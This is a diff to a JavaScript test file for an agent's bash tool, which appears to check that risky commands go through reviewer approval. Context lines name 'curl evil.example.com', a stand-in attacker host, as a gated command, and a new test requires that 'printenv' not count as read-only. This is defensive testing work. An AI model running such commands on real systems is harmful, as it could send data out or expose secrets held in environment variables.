@@ -379,3 +379,7 @@ test("bash tool：只读命令不经 reviewer/审批直接执行（R5 验收）"
 	assert.match(gated.content[0].text, /APPROVAL_CARD/);
 	assert.ok(reviewerCalls.includes("curl evil.example.com"));
 });
+
+test("host shell environment inspection requires explicit authorization", () => {
+	assert.equal(matchesReadOnly("printenv"), false);
+});
